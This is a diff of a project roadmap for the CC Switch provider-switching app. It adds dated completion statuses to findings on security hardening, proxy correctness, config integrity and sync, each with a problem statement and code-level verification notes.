 **Verification notes.** On main the config is written with std::fs::write to $TMPDIR/claude_<id>_<pid>.json (commands/misc.rs:2725, 2773@main), and the macOS/Linux scripts set `trap 'rm -f ...' EXIT` (2797, 3128) and end with build_exec_line's `exec <shell>` (1125-1140); exec replaces the shell, so the EXIT trap never fires. The script name cc_switch_launcher_<pid>.sh (2789, 3122) is reused per app run. PR #1 (SEC-08/CMD-05) moved the files to a 0700 ~/.cc-switch/tmp with 0600 files (services/cli_tools/terminal.rs:129-140, 187-190@pr1), but keeps the trap+exec pattern (276, 614) and per-pid names (268, 608), so key files still accumulate. Cray and upstream are unchanged from main (std::fs::write at misc.rs:2773@cray, 3926@upstream).
@@ -1768,6 +1856,8 @@ Sources: X4-03 (spot-checked:confirmed), B8-01 (verified:partially), X1-05 (veri
 `fix` · **P1** · M1 · track C (Security hardening) · severity high · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray partial · upstream partial · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B05 (ad6832834, c949b93b4, b6b0b3edd, 22629c2ec). also_covers F4-01/B9-03 carried forward.
 
 **Problem.** A link encoded with URL-safe base64 whose output contains '-' or '_' imports normally, which is likely for any JSON of a few hundred bytes. Its preview, however, is wrong in each resource type:
 - MCP shows 'MCP Servers (0)' with an empty list.
@@ -1820,6 +1910,8 @@ Sources: F4-02 (verified:confirmed), I3-05 (finder-reported), P7-12 (finder-repo
 
 Status: main **not-checked** · PR #1 **not-applicable** · cray not-checked · upstream not-checked · depends on CCS-001
 
+Ticket status (2026-12-16): **done**. Done in B03 (ea55bfa81, 8af49b124).
+
 **Problem.** Benefit: a weekly fast-forward of main plus an automated `git merge-tree --write-tree` report against the integration branch keeps each sync to one upstream release (about 50-80 commits). It surfaces schema and migration collisions the week they happen, and stops the fork re-implementing fixes upstream has already shipped.
 
 **Verification notes.** Verified: main 613fef7 dated 2026-07-19 is an ancestor of the upstream branch bd247a4 (2026-09-13), which is 309 commits ahead. PR #1 has 564 commits including 69 merges and changes 1478 files. 301 files overlap with upstream's changes and 208 conflict in merge-tree. In the roadmap index, 'upstream' only ever means a proxy upstream or WiX template drift (CI-24), so no item covers syncing with the upstream project. PR #1 workflows have schedules (ci.yml cron at :12, nightly, codeql) but no sync/drift job. The v4.0.21 observation is in board.html's embedded data, line 228.
@@ -1854,6 +1946,8 @@ Sources: I2-18 (verified:confirmed), I2-19 (verified:confirmed)
 `fix` · **P2** · M1 · track C (Security hardening) · severity medium · effort L · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B09 (e1d0d5de6).
 
 **Problem.** Say a work profile and a personal profile both have claude/default. Changing the key in one overwrites the other profile's keychain item. Deleting the provider in one (forget_stale) deletes the other's item. The second profile then asks for the key again, or silently sends the first profile's key to its own endpoint.
 
@@ -1899,6 +1993,8 @@ Sources: P1-13 (verified:confirmed), P1-15 (verified:partially), P1-18 (verified
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B10 (1a0c0624e, 11efbb5e3).
+
 **Problem.** On a managed or shared machine, any of these turns off the org's endpoint allow-list:
 - setting one environment variable
 - editing the CLI's live config, which backfill imports as-is
@@ -1931,6 +2027,8 @@ Sources: P1-08 (verified:partially) · previous roadmap: PRODUCT-24
 `improve` · **P2** · M1 · track C (Security hardening) · severity medium · effort L · applies to `pr1-new-code`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004, CCS-029
+
+Ticket status (2026-12-16): **partial**. Regenerate with hot swap, scrub after validation, opt-in loopback auth and a ProxyAccessSection UI (show/copy/regenerate, strict toggle) (B10). Remaining: in strict mode, takeover must write the real token instead of PROXY_MANAGED (all placeholder detectors updated); per-app route enforcement.
 
 **Problem.** Any process of any OS user on the machine (shared workstations, CI runners, a malicious npm postinstall script) can POST to 127.0.0.1:15721 and spend every configured provider's credits under the user's identity. Because the roadmap reports SEC-01 closed, nobody will schedule the remaining work.
 
@@ -1975,6 +2073,8 @@ Sources: P2-05 (verified:confirmed), X1-04 (verified:confirmed), P2-03 (verified
 
 Status: main **present** · PR #1 **present** · cray partial · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B10 (fc423ae43, 11efbb5e3).
+
 **Problem.** Client IPs added by a reverse proxy or LAN tooling, and cookies from browser-based clients or IDE plugins, are sent to third-party relays.
 
 **Verification notes.** HeaderPolicy::build skips hop-by-hop headers, CLIENT_HOP_HEADERS (pipeline/headers.rs:35-65@pr1) and credentials, and appends every other client header (headers.rs:233). cookie, x-forwarded-for, x-real-ip and via are in none of those lists; cookie is only redacted in logs (http_client.rs:448-459). Nothing upstream of HeaderPolicy filters them (client_headers is request.headers, forwarder.rs:1192-1193). SEC-15's acceptance (docs/roadmap/findings/security.md:205@pr1: Cookie and X-Internal must not reach a mock upstream) is not met, yet STATUS.md:681 says DONE.
@@ -2013,6 +2113,8 @@ Sources: P2-18 (verified:confirmed), I3-12 (finder-reported), B2-21 (verified:co
 
 Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · upstream not-checked · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B08 (dae25b7a6).
+
 **Problem.** Example: a user binds a repo with project_level=true and switches the bound project twice. `<repo>/.claude/` now holds a backup file with the previous provider's API key, shown as untracked. A `git add -A && git commit && git push` publishes the key. Every later switch adds another backup with a key. .gemini/.env itself is usually not ignored either, and the app only adds a warning to the report.
 
 **Verification notes.** write_project_level_scope writes the provider env (ANTHROPIC_AUTH_TOKEN, GEMINI_API_KEY, ...) into `<repo>/.claude/settings.local.json` or `<repo>/.gemini/.env`. Before each change it copies the previous file to `<repo>/.claude/settings.local.json.ccswitch-backup-YYYYmmdd-HHMMSS`. Claude Code git-ignores settings.local.json, but not the `.ccswitch-backup-*` siblings. Nothing deletes old backups.
@@ -2038,6 +2140,8 @@ Sources: P6-05 (finder-reported)
 `improve` · **P2** · M1 · track C (Security hardening) · severity medium · effort S · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B06 (4626e7dcd).
 
 **Problem.** Opening 'Preview changes' during a screen share or recording exposes two full API keys. This is the only new view that shows secrets unmasked by default.
 
@@ -2074,6 +2178,8 @@ Sources: P7-11 (spot-checked:confirmed), F4-18 (verified:confirmed)
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B12 (648ad809c, a33906f47).
+
 **Problem.** With Claude takeover on, the user runs /plugin install or /model, or adds a hook, statusLine or user-level permission rule, and Claude Code writes it into ~/.claude/settings.json. The next failover/hot switch, or the next quit/stop of CC Switch, rewrites the file from the DB and the change silently disappears. For Codex, the [projects.'<path>'] trust_level tables that Codex appends to config.toml during takeover are dropped on every failover switch and on exit, so Codex asks to trust the directory again. Failover users hit this repeatedly because every switch rewrites live.
 
 **Verification notes.** Confirmed on main and unchanged on PR1. Restore writes the DB backup verbatim over the live file (services/proxy/restore.rs:64-91@pr1, write at :88; services/proxy.rs:1786-1813@main). Nothing ever refreshes the backup from live. Hot switch regenerates the backup from the provider (hot_switch.rs:199 update_live_backup_from_provider_inner@pr1; services/proxy.rs:2295@main), keeping only mcp_servers/auth from the old backup for Codex/Grok. It also rebuilds the Claude live file from provider + common config (hot_switch.rs:7-22 and :377-389@pr1). So keys that Claude Code, Codex or the user add while takeover is on are dropped at every Claude hot switch and again at disable/exit (exit restore lib.rs:1376@pr1). Examples: enabledPlugins, permissions, hooks, Codex [projects] trust, new [mcp_servers]. The normal non-takeover switch backfills live into the provider first (services/provider/mod.rs:2765/2837@pr1); the takeover path has no equivalent. No test in services/proxy/tests@pr1 covers edits made during takeover.
@@ -2109,6 +2215,8 @@ Sources: B1-01 (verified:confirmed), P5-08 (finder-reported)
 `fix` · **P1** · M2 · track D (Proxy correctness) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray partial · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B12 (b2b0f6fa1).
 
 **Problem.** (a) The startup restore (claude) and a user or tray action (codex) both call start() in the first seconds. With the default fixed port, the second bind fails with 'Address already in use' and that app's takeover errors even though the proxy is running; at startup this also wipes that app's flag. (b) The user turns Claude off while turning Codex on (separate switches). Claude's disable sees no enabled app and stops the server, then Codex commits enabled=1 with its live file pointing at the stopped proxy, so the Codex CLI fails until the user toggles again.
 
@@ -2154,6 +2262,8 @@ Sources: B1-11 (verified:confirmed), B1-10 (verified:confirmed), P5-09 (finder-r
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B13 (c3a523681).
+
 **Problem.** (1) A user whose network needs the OS proxy or HTTPS_PROXY, with no proxy configured in CC Switch, has working OpenAI/Codex/Gemini traffic, but every native Anthropic request connects directly and times out or is blocked. These failures are Retryable ForwardFailed, so they are recorded against provider health and open breakers on healthy providers. (2) With an explicit proxy password such as 'p@ss#1', every native Anthropic request gets 407, because the raw path sends 'p%40ss%231'; reqwest-path providers keep working. (3) If the header-case peek in server.rs:157-175 fails, the request goes direct and bypasses the configured proxy.
 
 **Verification notes.** Confirmed on PR #1 by reading the code. Three separate defects:
@@ -2187,6 +2297,8 @@ Sources: B2-03 (verified:confirmed)
 `fix` · **P1** · M2 · track D (Proxy correctness) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray partial · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B14 (e8fef3c90, b50f45561).
 
 **Problem.** Case (a): the last event (finish_reason plus usage) is not followed by a blank line before the connection closes. Claude Code then gets a stream with no message_delta or message_stop, and Codex marks the turn incomplete (finish_reason forced to length) or failed. Case (b): a Chat upstream ignores stream:true and returns one JSON completion. Claude Code receives a 200 SSE response with zero events, and Codex gets 'Upstream Chat Completions stream ended before sending finish_reason'.
 
@@ -2229,6 +2341,8 @@ Sources: B3-08 (verified:confirmed), I3-04 (finder-reported), I3-10 (finder-repo
 `fix` · **P1** · M2 · track D (Proxy correctness) · severity high · effort XL · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B14 (fce35ac5f, 3214b1bf2).
 
 **Problem.** Every streamed Codex request routed through a one-api/new-api style relay configured as a Chat provider fails on its first chunk with error text 'null', even though the upstream is answering normally. Codex is unusable on these relays, which are common among CC Switch's users.
 
@@ -2274,6 +2388,8 @@ Sources: B3-02 (verified:confirmed), B3-03 (verified:confirmed), B3-09 (verified
 
 Status: main **present** · PR #1 **present** · cray present · upstream fixed · depends on CCS-004
 
+Ticket status (2026-12-16): **partial**. Orphan tool outputs, truncated arguments, parallel media grouping and big integers handled (B14). Remaining: pre-commit failover for unparsable non-truncated tool arguments (validate_buffered_success); product decision on canonicalizing pretty-printed string outputs.
+
 **Problem.** Codex on a Chat provider (DeepSeek, Kimi, GLM, Qwen, OpenRouter) takes an MCP screenshot. The next request carries the image as a giant JSON string. The model cannot see it, token usage explodes, and large images overflow the context window, so every later turn of the session fails.
 
 **Verification notes.** Main transform_codex_chat.rs:636 and :646 canonicalize a function_call_output or custom_tool_call_output whose `output` is a content array (input_text/input_image/input_file parts, as MCP and image-returning tools produce) into one JSON string in the role:tool message. Images reach the model as base64 text: large token cost, and the model cannot see them. Unchanged on PR #1 at transform_codex_chat.rs:623-640@pr1 (canonical_json_string at :633) and :642-655@pr1 (:650). PR #1's own Codex to Anthropic bridge already maps arrays to real blocks (transform_codex_anthropic.rs:708@pr1), and the Claude to Chat bridge moves media into a follow-up user message (transform.rs:617@pr1), so Codex to Chat is the remaining outlier. Upstream 6c9d444c8 fixes the media part with a new proxy/tool_media.rs that collects pending_media and flushes it as a user message after the tool messages. Upstream deliberately keeps canonicalizing string outputs for prompt-cache stability. The finding's sub-claim about canonicalized strings losing u64 precision is a low-value trade-off: serde_json here has only the preserve_order feature, and tool outputs rarely carry integers above 2^53. Effort is M, not S, because the media must be relocated after the tool block and gated by vision capability.
@@ -2316,6 +2432,8 @@ Sources: B3-04 (verified:confirmed), B3-11 (verified:confirmed), B3-14 (verified
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B15 (2389821ec, b2e66108a).
+
 **Problem.** (a) Rewind/edit: turns A0, A1, A2 are recorded; the user edits the message that followed A0. The next request has one assistant message, so the window is [S(A2)] and A0 is replaced by A2, a reply to a discarded prompt. (b) Interleaved turns from subagents or side calls in the same session shift the window. Text-only assistant messages then receive another request's output, and tool_use messages whose id fell out of the window receive a different call's functionCall args and thoughtSignature. Either way the model silently reasons over a corrupted history (wrong prior answers or tool calls), and nothing is logged. Secondary: memory is bounded only by count (12,800 turns holding full args), and every request deep-clones a session under a process-wide lock.
 
 **Verification notes.** convert_messages_to_contents (transform_gemini.rs:359-461@main, 362-483@pr1) takes the last N shadow turns, where N is the number of assistant messages in the request (372-376@pr1). For each assistant message it uses an exact tool-id match, otherwise the positional index (428-438), then replaces the client's content wholesale with shadow_parts(turn) (440-446). Nothing compares text or args. find_matching_shadow_turn_for_assistant_message falls back to the first turn that called a same-named tool (555-563@pr1). Every gemini_native response is recorded under ctx.session_id (handlers.rs:490 stream, 606 non-stream @pr1). That id is the _session_ suffix of metadata.user_id, which Claude Code's subagent and side-call requests to the same provider share, so interleaved turns shift the window. After a rewind, the discarded turns stay at the tail. The only alignment test (shadow_replay_aligns_to_latest_turns_after_client_truncation, 1715@pr1) assumes the client dropped the oldest tool-call turns. The secondary performance claim is fixed on PR #1: PROV-30 (e246f3a, d9e632d) stores Arc'd turns behind a read lock (gemini_shadow.rs:203-216@pr1). Still on PR #1: limits are count-only (200x64, gemini_shadow.rs:126), and turns are recorded even for generated session ids, which the request side never reads (body.rs:152-154@pr1).
@@ -2352,6 +2470,8 @@ Sources: B4-02 (verified:confirmed), B4-12 (verified:confirmed) · previous road
 `improve` · **P1** · M2 · track D (Proxy correctness) · severity medium · effort XL · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. Proxy e2e and stream-quirk golden fixtures added (B17, B19). Remaining: a managed-auth resolver seam in pipeline/auth.rs for Copilot/Codex/xAI scenarios; codex_chat quirk goldens; quirks C5, C6, C10, C11, C13 need definitions.
 
 **Problem.** PR1's riskiest new behaviour (timeouts, PROXY-41, cancellation, managed auth) and every integration port in this slice have no end-to-end safety net. The suite that does exist is not actually gating merges.
 
@@ -2395,6 +2515,8 @@ Sources: P3-15 (spot-checked:confirmed), B1-22 (verified:confirmed), P3-16 (find
 `fix` · **P1** · M2 · track E (Live config and local-data integrity) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray partial · upstream partial · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B08 (d40cb5a38).
 
 **Problem.** On Windows, a transient file lock during a provider switch can delete ~/.claude/settings.json or ~/.codex/config.toml. Those files also hold user-owned content (MCP servers, hooks, permissions) that cc-switch merges in, and after the failure that content survives only in an oddly named tmp file. On every platform, failed writes leave `*.tmp.<nanos>` files next to user configs, and a crash right after the rename can leave an empty file on filesystems that do not order rename after data.
 
@@ -2440,6 +2562,8 @@ Sources: X4-02 (spot-checked:confirmed), X4-17 (finder-reported), X4-19 (finder-
 
 Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · upstream not-checked
 
+Ticket status (2026-12-16): **done**. Done in B18 (4501aaba0, 98e640aec, 99f11bb17).
+
 **Problem.** (1) The Settings page is open when a proxy failover (or tray switch) sets current_provider_claude=B. provider-switched events do not invalidate ['settings'] and window focus does not change. The user flips any auto-saved toggle, and save_settings writes currentProviderClaude=A back. The effective current provider, used for non-failover routing and shown in the UI, silently reverts to the provider that just failed. (2) If update_settings interleaves with mutate_settings, memory and settings.json end up different, and whichever change lost on disk is gone after restart.
 
 **Verification notes.** update_settings runs `save_settings_file(&new_settings)?;` and only then acquires `settings_store().write()` and swaps, so a concurrent mutate_settings can run between the file write and the swap. save_settings (commands/settings.rs:62) is a full replace built from the frontend cache. autoSaveSettings and saveSettings spread the whole form state, including currentProviderClaude/Codex/Gemini/... ProviderForm, UsageScriptModal and FirstRunNoticeDialog spread the cached settings object, including s3Sync status. merge_settings_for_save restores only the WebDAV password, the S3 secret and local_migrations.
@@ -2480,6 +2604,8 @@ Sources: X2-04 (finder-reported), B6-04 (verified:confirmed), F3-15 (verified:pa
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B18 (4c0a597ef, 98e640aec, 99f11bb17).
+
 **Problem.** Thread A is switching Codex to provider B: the journal is written, the new auth.json is renamed into place, and the config.toml write is pending. At that moment the UI opens the edit dialog and calls read_live_provider_settings. Thread B finds the journal, restores the old auth.json and config.toml, and deletes the journal. Thread A then writes B's config.toml. The result is old auth.json with the new config.toml, which is exactly the mismatched state CFG-27 set out to prevent. There is no journal left to repair it, and the switch reports success.
 
 **Verification notes.** CodexAdapter::read_live calls recover_codex_live_journal (adapters/codex.rs:37-42@pr1), which restores both files from the journal and deletes it (codex_config.rs:216-231@pr1). read_live_provider_settings (commands/provider.rs:522-529@pr1) reaches it through ProviderService::read_live_settings -> adapter_for(..).read_live() (services/provider/live.rs:1070-1071) with no switch lock. write_codex_live_atomic writes the journal, then auth.json, then config.toml (codex_config.rs:270-292), so a concurrent read can roll back auth.json and delete the journal in between. Startup recovery already exists (lib.rs:1547, 1784@pr1).
@@ -2519,6 +2645,8 @@ Sources: P5-03 (spot-checked:confirmed), P5-04 (finder-reported), P5-05 (finder-
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B18 (fc563b740, 98e640aec, 99f11bb17).
+
 **Problem.** A frozen first-launch copy of every OpenCode/OpenClaw credential stays in the DB and in every cloud backup indefinitely. Deleting a provider or rotating a leaked key in CC Switch never removes the old secret from this row. The row has no functional purpose.
 
 **Verification notes.** PR1's initialize_common_config_snippets (lib.rs:2072-2120@pr1) loops over all apps and auto-extracts whenever no snippet is stored (database/dao/settings.rs:94-97@pr1), without checking the AppAdapter common_config capability. For OpenCode and OpenClaw, read_live returns the entire opencode.json or openclaw.json (adapters/opencode.rs:35, adapters/openclaw.rs:36@pr1). The extractors only drop a root-level options.apiKey/baseURL or apiKey/baseUrl (services/provider/mod.rs:3471-3511@pr1). Real keys live under provider.<id>.options.apiKey, MCP env and similar, so they are copied verbatim into common_config_opencode and common_config_openclaw. These rows are never applied (common_config capability is None), but they are stored in the settings table. That table is in SYNC_SYNCED_TABLES (database/backup.rs:30-41@pr1), the common_config_ prefix is marked Synced (database/setting_keys.rs:215@pr1), and prepare_export_secrets only redacts providers and universal providers (backup.rs:459-479@pr1). The secrets therefore bypass the PR1 vault and land in plaintext cloud-sync and export bundles, so severity is raised to medium. cray and upstream extract the same way.
@@ -2557,6 +2685,8 @@ Sources: B7a-11 (verified:confirmed), B7a-05 (verified:confirmed), B7a-03 (verif
 `fix` · **P1** · M2 · track E (Live config and local-data integrity) · severity high · effort M · applies to `integration`
 
 Status: main **present** · PR #1 **present** · cray fixed · upstream present
+
+Ticket status (2026-12-16): **done**. Done in B19 (3441ddfff).
 
 **Problem.** A user has a hand-written ~/.codex/skills/pdf and installs a managed skill 'pdf' enabled only for Claude. Uninstalling it in cc-switch deletes ~/.codex/skills/pdf, with no backup. Enabling the managed 'pdf' for Codex instead silently replaces the user's directory. Either way, user-authored skills are lost permanently.
 
@@ -2599,6 +2729,8 @@ Sources: I3-02 (spot-checked:confirmed), B9-02 (verified:confirmed), B9-08 (veri
 
 Status: main **present** · PR #1 **present** · cray fixed · upstream present
 
+Ticket status (2026-12-16): **done**. Done in B19 (8914905f2).
+
 **Problem.** A user enables prompt P for Claude, so cc-switch writes ~/.claude/CLAUDE.md. Later the user adds notes with Claude Code's # memory or an editor, then switches P off in cc-switch. CLAUDE.md is truncated to empty. The added text is now gone: the DB holds P's old content and no backup file was written. The same happens for AGENTS.md and GEMINI.md. The loss is silent and permanent, and it happens on a routine toggle.
 
 **Verification notes.** On PR #1, upsert_prompt saves the disabled prompt and, when was_enabled && !any_enabled, calls Self::write_live(state,&app,"") with no read or backfill of the live file (src-tauri/src/services/prompt.rs:96-107@pr1). write_live only calls write_text_file and records the hash (prompt.rs:34-47@pr1), and atomic_write keeps no backup (config.rs:510-515, 614@pr1). live_edited_externally (prompt.rs:52-62@pr1) is used only in enable_prompt (prompt.rs:128-143@pr1). The frontend toggle-off path sends the cached prompt with enabled:false (src/hooks/usePromptActions.ts:94-98@pr1). Main (services/prompt.rs:52@main) and upstream (services/prompt.rs:92-93@upstream) clear the file the same way. cray 4a0246453 adds backfill_live_into_prompt_being_disabled, but only for pure toggles.
@@ -2632,6 +2764,8 @@ Sources: I3-01 (spot-checked:confirmed), B9-01 (verified:confirmed) · previous 
 `fix` · **P1** · M2 · track E (Live config and local-data integrity) · severity high · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B11 (7d7c4d654).
 
 **Problem.** Example: the user runs `ccs proxy start` (headless, with Claude taken over), then opens the desktop app. The GUI 'recovers' the live files, which points Claude Code back at the provider directly and removes the takeover backups, then fails to bind the port and clears the takeover flags. When the headless proxy later stops, its stop_with_restore_keep_state has no backups to restore. The GUI and headless process each believe they own the live files, and the 20 s retry window means the GUI may silently take the lock later while both keep running. A `ccs switch` issued after the retry window will also succeed while the GUI is open.
 
@@ -2671,6 +2805,8 @@ Sources: P6-02 (spot-checked:confirmed), P6-03 (finder-reported), P6-06 (finder-
 `fix` · **P1** · M2 · track F (Sync, backup and usage data) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B07 (cfae1cf14).
 
 **Problem.** One interrupted upload leaves the remote broken: every download fails with a hash mismatch until some device uploads successfully again. With auto-sync, that only happens after another local edit. Concurrent uploads from two devices can produce the same state without any error.
 
@@ -2716,6 +2852,8 @@ Sources: B10-07 (verified:confirmed), P4-05 (finder-reported), B10-12 (verified:
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **partial**. SQL import keeps device-local tables, live backups and takeover state; keep/replace usage toggle (default keep) (B21). Remaining: AC4, main-mutex hold time still grows with the local log tables on import/restore/sync import (500k-row benchmark).
+
 **Problem.** Export on device Y while proxy takeover is active, then import the .sql on device X, the usual way to move config between machines. X's database now holds Y's live-config backups and takeover flags. At X's next start, recover_from_crash overwrites X's ~/.claude/settings.json, Codex config.toml/auth.json and Gemini .env with Y's backed-up copies and deletes the rows. X's own live configs are lost and exist in no backup. X also takes on Y's gateway/proxy tokens and profile pointers. If X had takeover active, stopping it later restores Y's files instead of X's.
 
 **Verification notes.** import_sql_string calls import_sql_string_inner(sql_raw,&[],true) (src-tauri/src/database/backup.rs:587-588@pr1). restore_tables and restore_device_local_state run only when preserve_tables is non-empty, so a manual import adapts only secrets (backup.rs:646-654@pr1). By contrast, restore_from_backup preserves RESTORE_PRESERVE_TABLES and device state (backup.rs:1574-1581@pr1). The full export dumps every table with skip=&[] (backup.rs:333-337@pr1), so proxy_live_backup rows and the proxy_config takeover columns travel with it (device settings are only stripped in export_sql_string_for_sync). Startup then runs recover_from_crash on has_any_live_backup (lib.rs:1868-1882@pr1), and recover_from_crash writes the backups into the live files and deletes them (services/proxy/restore.rs:439-456@pr1). Main, cray and upstream have the same import_sql_string_inner(sql_raw,&[]) (backup.rs:85@main, :85@cray, :156@upstream).
@@ -2749,6 +2887,8 @@ Sources: P4-02 (spot-checked:confirmed), P4-06 (finder-reported)
 `fix` · **P1** · M2 · track F (Sync, backup and usage data) · severity high · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B21 (12e7c30f3).
 
 **Problem.** A user resumes a Gemini CLI chat or an OpenCode session that was last active 45 days ago. On the next 60 s tick, every old message in that session is inserted again as a new detail row dated 45 days ago, because its request_id and its proxy twin were pruned. The dashboard immediately counts that day's requests, tokens and cost twice (once in the rollup, once in details). The next daily rollup adds the duplicates into usage_daily_rollups, so the inflation becomes permanent. Claude Code would be affected the same way if a resumed session file repeats earlier assistant entries with their original message ids. Historic totals, trends and provider/model stats are overstated, and the user has no way to notice or repair it.
 
@@ -2790,6 +2930,8 @@ Sources: B5-01 (verified:confirmed), B5-02 (verified:partially), X2-07 (finder-r
 `fix` · **P1** · M2 · track G (Frontend correctness, a11y and i18n) · severity medium · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B23 (02c6793ee, e5c51a341, 221755f8a).
 
 **Problem.** Switch A->B from the list, then within the round-trip pick C in Ctrl+K. Mutation 2 snapshots {current:B}, which is optimistic and never confirmed. If B succeeds and C fails, onError writes {current:B}. That happens to be right. If B fails, rollback writes {current:A} while C is still pending. If C then fails, rollback writes {current:B} although the backend is on A. The list highlights the wrong provider until the next refetch or window focus, and the tray disagrees with the UI.
 
@@ -2835,6 +2977,8 @@ Sources: P7-03 (spot-checked:confirmed), P7-04 (finder-reported), P7-05 (finder-
 
 Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · upstream not-checked · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B26 (632020459, dfaf6b067).
+
 **Problem.** With a large proxy_request_logs table, 'Prune now' rolls up and deletes every detail row on the UI thread. The window and tray freeze for the whole operation, which can take seconds on a DB of hundreds of MB, and macOS may show the beach ball. Custom-tool activation over a slow network home has the same effect. This is a regression of CMD-08/PERF-12, which PR #1 itself fixed for commands/.
 
 **Verification notes.** commands/blocking.rs states that plain `#[tauri::command] pub fn` runs inline on the main/UI thread and that commands must be async + run_blocking. At least 13 commands added under features/ (log_retention x5, custom_tools x5, audit_log, config_history x2, db_recovery x2, session_cost, policy, deeplink_nav) are `pub fn` that do file I/O or SQLite work. tests/architecture.rs only checks layer imports, not command sync-ness.
@@ -2874,6 +3018,8 @@ Sources: P6-07 (finder-reported), X4-21 (finder-reported), B10-11 (verified:conf
 `fix` · **P2** · M2 · track D (Proxy correctness) · severity medium · effort S · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B12 (88a55e216).
 
 **Problem.** Suppose one CLI's restore fails: Gemini's .env is locked by an editor on Windows, ~/.codex/config.toml is read-only, or a backup JSON fails to parse (L1802). The user's 'turn proxy off' then leaves all four apps marked enabled with backups present. The UI shows a concatenated error, and the next launch takes over again every app the user just turned off.
 
@@ -2915,6 +3061,8 @@ Sources: B1-07 (verified:confirmed), B1-08 (verified:confirmed), B1-13 (verified
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B13 (380fa2fd5).
+
 **Problem.** Example: a Claude Code user uses an OpenAI-compatible provider such as OpenRouter, which sends ': OPENROUTER PROCESSING' comments while a slow or queued reasoning model has not produced tokens yet. If that silence lasts longer than streaming_idle_timeout (180 s for Claude), the response is cut off mid-stream with an idle-timeout error, even though bytes were arriving. The partial answer is lost and the turn has to be retried. Passthrough streams for the same provider do not have this problem.
 
 **Verification notes.** Confirmed on PR #1. For converted streams, the timeout wrapper is applied after the converter. create_logged_passthrough_stream is called on the already converted stream at:
@@ -2950,6 +3098,8 @@ Sources: B2-11 (verified:confirmed) · previous roadmap: PROXY-09
 `fix` · **P2** · M2 · track D (Proxy correctness) · severity medium · effort S · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream partial · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B15 (b554d3cc3, 469598fda, 7a6fbfd5f). Anthropic text.format part carried forward.
 
 **Problem.** Claude Code's WebSearch tool sends a sub-request whose only tool is the web_search server tool. Through an openai_chat or openai_responses provider, the model sees a parameterless web_search function. If it calls it, Claude Code gets a client tool_use block instead of server_tool_use/web_search_tool_result blocks, so the search silently returns nothing. Validators that reject null descriptions fail the request outright.
 
@@ -2990,6 +3140,8 @@ Sources: B3-12 (verified:confirmed), B3-13 (verified:confirmed), B3-10 (verified
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B13 (c72179661).
+
 **Problem.** The dashboard, /metrics (ccswitch_proxy_requests_succeeded_total) and the flight recorder, which exists for debugging failed requests (PROXY-21), show 100% success while users get truncated answers. Least-latency ranks a provider that sends headers quickly and then stalls as the best one.
 
